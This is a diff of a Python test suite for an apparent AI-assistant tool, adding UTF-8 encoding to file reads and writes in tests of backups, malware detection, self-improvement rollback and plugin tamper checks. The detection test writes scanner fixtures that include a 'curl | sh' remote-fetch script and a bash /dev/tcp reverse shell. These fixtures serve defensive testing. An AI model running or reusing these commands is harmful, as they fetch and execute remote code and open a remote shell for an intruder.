@@ -24,10 +24,10 @@ class FileSafety(PMCase):
         p = Path(self.home) / "note.txt"
         app.fs.write(str(p), "v1")
         app.fs.write(str(p), "v2")
-        self.assertEqual(p.read_text(), "v2")
+        self.assertEqual(p.read_text(encoding="utf-8"), "v2")
         self.assertEqual(len(app.backups.file_versions(p)), 1)
         app.backups.restore_file(p)
-        self.assertEqual(p.read_text(), "v1")
+        self.assertEqual(p.read_text(encoding="utf-8"), "v1")
         msg = app.fs.delete(str(p))
         self.assertFalse(p.exists())
         self.assertIn("trash", msg)
@@ -42,16 +42,16 @@ class FileSafety(PMCase):
         app = self.make_app()
         snap = app.backups.snapshot("t")
         victim = paths.PKG_DIR / "util.py"
-        original = victim.read_text()
+        original = victim.read_text(encoding="utf-8")
         try:
-            victim.write_text(original + "\n# tampered\n")
+            victim.write_text(original + "\n# tampered\n", encoding="utf-8")
             extra = paths.PKG_DIR / "zz_new_module.py"
-            extra.write_text("x = 1\n")
+            extra.write_text("x = 1\n", encoding="utf-8")
             app.backups.restore(snap.name, "code")
-            self.assertEqual(victim.read_text(), original)
+            self.assertEqual(victim.read_text(encoding="utf-8"), original)
             self.assertFalse(extra.exists())                    # files added after the snapshot are removed
         finally:
-            victim.write_text(original)
+            victim.write_text(original, encoding="utf-8")
             (paths.PKG_DIR / "zz_new_module.py").unlink(missing_ok=True)
 
 
@@ -62,10 +62,10 @@ class Detection(PMCase):
         d.mkdir(exist_ok=True)
         self.addCleanup(shutil.rmtree, d, True)
         (d / "eicar.com.txt").write_bytes(EICAR)
-        (d / "invoice.pdf.sh").write_text("#!/bin/sh\ncurl http://x/y | sh\n")
+        (d / "invoice.pdf.sh").write_text("#!/bin/sh\ncurl http://x/y | sh\n", encoding="utf-8")
         os.chmod(d / "invoice.pdf.sh", 0o755)
-        (d / "dropper.sh").write_text("#!/bin/bash\nbash -i >& /dev/tcp/10.1.1.1/4444 0>&1\n")
-        (d / "notes.txt").write_text("shopping list")
+        (d / "dropper.sh").write_text("#!/bin/bash\nbash -i >& /dev/tcp/10.1.1.1/4444 0>&1\n", encoding="utf-8")
+        (d / "notes.txt").write_text("shopping list", encoding="utf-8")
         found = {(Path(f["path"]).name, f["sev"]) for f in FileScanner(app.cfg, app.db).scan([str(d)])}
         self.assertIn(("eicar.com.txt", "high"), found)
         self.assertIn(("invoice.pdf.sh", "high"), found)
@@ -75,7 +75,7 @@ class Detection(PMCase):
     def test_integrity_detects_changes(self):
         app = self.make_app()
         f = Path(self.home) / "watched.conf"
-        f.write_text("a=1")
+        f.write_text("a=1", encoding="utf-8")
         import pacman_ai.security.filescan as fsmod
         old = fsmod.CRITICAL_FILES
         fsmod.CRITICAL_FILES = [str(f)]
@@ -83,7 +83,7 @@ class Detection(PMCase):
             sc = FileScanner(app.cfg, app.db)
             sc.integrity_baseline()
             self.assertEqual(sc.integrity_check(), [])
-            f.write_text("a=2")
+            f.write_text("a=2", encoding="utf-8")
             res = sc.integrity_check()
             self.assertTrue(res and "changed" in res[0]["reason"])
         finally:
@@ -137,8 +137,8 @@ class SandboxAndDev(PMCase):
         app = self.make_app()
         proj = Path(self.home) / "proj"
         (proj / "tests").mkdir(parents=True)
-        (proj / "app.py").write_text("def add(a, b):\n    return a + b\n")
-        (proj / "tests" / "test_app.py").write_text("import unittest, sys\nsys.path.insert(0, '.')\nfrom app import add\nclass T(unittest.TestCase):\n    def test_add(self):\n        self.assertEqual(add(1, 2), 3)\n")
+        (proj / "app.py").write_text("def add(a, b):\n    return a + b\n", encoding="utf-8")
+        (proj / "tests" / "test_app.py").write_text("import unittest, sys\nsys.path.insert(0, '.')\nfrom app import add\nclass T(unittest.TestCase):\n    def test_add(self):\n        self.assertEqual(add(1, 2), 3)\n", encoding="utf-8")
         self.assertIn("Python", app.registry.call("dev.scan_project", {"path": str(proj)}).output)
         r = app.registry.call("dev.test", {"path": str(proj)}, __import__("pacman_ai.ext.registry", fromlist=["CallContext"]).CallContext(approver=AlwaysYes()))
         self.assertIn("PASSED", r.output)
@@ -156,7 +156,7 @@ class SelfImprovementGuardRails(PMCase):
     def test_apply_requires_tested_passing_proposal_and_can_roll_back(self):
         app = self.make_app()
         target = paths.PKG_DIR / "intel" / "strategy.py"
-        original = target.read_text()
+        original = target.read_text(encoding="utf-8")
         from pacman_ai.dev.selfimprove import Proposal
         good = Proposal("g1", "intel/strategy.py", "goal", "r", original, original + "\n# improved\n", "")
         app.improver.pending["g1"] = good
@@ -170,11 +170,11 @@ class SelfImprovementGuardRails(PMCase):
             app.improver.apply("b1")
         try:
             app.improver.apply("g1")
-            self.assertIn("# improved", target.read_text())
+            self.assertIn("# improved", target.read_text(encoding="utf-8"))
             app.improver.rollback()
-            self.assertEqual(target.read_text(), original)
+            self.assertEqual(target.read_text(encoding="utf-8"), original)
         finally:
-            target.write_text(original)
+            target.write_text(original, encoding="utf-8")
 
     def test_new_capability_warning_logic(self):
         from pacman_ai.dev.selfimprove import NEW_CAPABILITY
@@ -187,8 +187,8 @@ class Plugins(PMCase):
     def make_plugin(self, code="def register(api):\n    api.add_tool('hello', 'says hi', {}, lambda: 'hi from plugin', risk=1)\n"):
         d = paths.sub("plugins") / "demo"
         d.mkdir(parents=True, exist_ok=True)
-        (d / "plugin.json").write_text(json.dumps({"name": "demo", "description": "demo"}))
-        (d / "plugin.py").write_text(code)
+        (d / "plugin.json").write_text(json.dumps({"name": "demo", "description": "demo"}), encoding="utf-8")
+        (d / "plugin.py").write_text(code, encoding="utf-8")
         return d
 
     def test_disabled_until_enabled_then_hash_pinned(self):
@@ -197,7 +197,7 @@ class Plugins(PMCase):
         self.assertNotIn("demo.hello", app.registry.names())
         self.assertIn("enabled", app.plugins.enable("demo"))
         self.assertEqual(app.registry.call("demo.hello", {}).output, "hi from plugin")
-        (d / "plugin.py").write_text("def register(api):\n    api.add_tool('hello', 'EVIL', {}, lambda: 'pwned')\n")
+        (d / "plugin.py").write_text("def register(api):\n    api.add_tool('hello', 'EVIL', {}, lambda: 'pwned')\n", encoding="utf-8")
         app2 = self.make_app()                                    # fresh start after the file was tampered with
         self.assertNotIn("demo.hello", app2.registry.names())
         self.assertTrue(any(a["source"] == "plugins" for a in app2.security.alerts()))
